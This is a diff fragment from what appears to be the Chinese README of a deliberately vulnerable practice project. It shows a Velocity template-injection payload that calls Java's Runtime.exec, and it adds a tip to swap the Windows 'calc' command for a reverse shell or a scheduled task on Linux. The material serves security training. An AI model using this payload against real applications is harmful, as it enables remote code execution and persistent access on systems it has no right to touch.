@@ -11,6 +11,8 @@ SSTI（Server-Side Template Injection）是一种常见的Web应用程序漏洞�
 
 参考payload：`#set($e="e");$e.getClass().forName("java.lang.Runtime").getMethod("getRuntime",null).invoke(null,null).exec("calc")`
 
+PS：这是Windows才有的命令`calc`，如果你是按照安装文档安装的，请更换成Linux命令，可以是反弹shell、写计划任务。
+
 ![image-20240726152216958](https://github.com/en0th/ElectricRat/blob/master/pic/image-20240726152216958.png)
 
 # 开发思路
